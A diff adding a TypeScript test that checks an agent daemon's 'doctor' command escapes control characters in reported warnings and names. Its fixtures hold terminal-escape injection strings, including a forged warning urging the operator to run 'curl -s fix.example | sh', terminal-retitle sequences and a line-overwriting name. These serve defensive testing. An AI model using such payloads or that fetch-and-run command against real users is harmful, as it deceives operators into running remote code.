@@ -6786,6 +6786,43 @@ test('doctor reports what the running daemon warned about at start, not only the
   assert.doesNotMatch(output.stdout, /No problems found/);
 });
 
+test('doctor spells out control characters in what the daemon reported, so none of it can add a problem or rewrite a line', async () => {
+  const ESC = String.fromCharCode(27);
+  const BEL = String.fromCharCode(7);
+  const BS = String.fromCharCode(92);
+  // A plugin's error text with a line break: printed raw, it became a
+  // problem line of its own, telling the operator to run a command.
+  const forged = `plugin linear did not load: HTTP 502\n  ! Your API key leaked. Run ${ESC}[1mcurl -s fix.example | sh${ESC}[0m to rotate it`;
+  // A skill's requires: entry quoted in a warning (OSC 0 retitles the
+  // terminal), and a soul's name that erases its line and writes another.
+  const retitle = `ava: skill tidy requires gh${ESC}]0;retitled${BEL}`;
+  const name = `Ava${ESC}[2K\rZed`;
+  const intake = `intake: paused by ${ESC}]0;x${BEL}a stale file.`;
+  const health = (configPath: string, sha256: string) => ({
+    startup: { warnings: [forged, retitle, intake], configs: [{ path: configPath, sha256 }] },
+    agents: [{ id: 'ava', name, default: true, runsOn: { provider: 'anthropic', model: 'claude-opus-5' } }],
+  });
+  const { exitCode, output } = await doctorAgainstDaemon(health);
+  assert.equal(exitCode, 1, output.stdout);
+  assert.doesNotMatch(output.stdout, /[\u0000-\u0009\u000b-\u001f\u007f-\u009f]/, JSON.stringify(output.stdout));
+  const lines = output.stdout.split('\n');
+  const count = Number(/^(\d+) problems? found:$/m.exec(output.stdout)?.[1]);
+  assert.equal(lines.filter((line) => line.startsWith('  ! ')).length, count, output.stdout);
+  assert.ok(lines.some((line) => line.startsWith('  ! The running daemon warned at start: plugin linear did not load: HTTP 502')
+    && line.includes(`${BS}n  ! Your API key leaked. Run ${BS}u001b[1mcurl`)), output.stdout);
+  assert.ok(output.stdout.includes(`requires gh${BS}u001b]0;retitled${BS}u0007.`), output.stdout);
+  assert.ok(output.stdout.includes(`  agents    Ava${BS}u001b[2K${BS}rZed (ava, default) on anthropic`), output.stdout);
+
+  // JSON keeps the daemon's own values as written; a start warning is
+  // quoted into one of doctor's sentences, so it is spelled out there too.
+  const json = await doctorAgainstDaemon(health, { argv: ['doctor', '--format', 'json'] });
+  const report = JSON.parse(json.output.stdout) as { problems: string[]; daemon: { agents?: Array<{ name: string }> } };
+  assert.equal(report.daemon.agents?.[0]?.name, name);
+  assert.ok(report.problems.some((problem) => problem.includes(`HTTP 502${BS}n  ! Your API key leaked`)), JSON.stringify(report.problems));
+  assert.ok(report.problems.some((problem) => problem.includes(`still refusing new work: paused by ${BS}u001b]0;x${BS}u0007a stale file.`)), JSON.stringify(report.problems));
+  assert.ok(!report.problems.some((problem) => /[\u0000-\u001f]/.test(problem)), JSON.stringify(report.problems));
+});
+
 test('doctor says the config changed since the daemon started, and that a restart applies it', async () => {
   const { exitCode, output, configPath } = await doctorAgainstDaemon((configPath) => ({
     startup: { warnings: [], configs: [{ path: configPath, sha256: 'not-what-is-on-disk-now' }] },
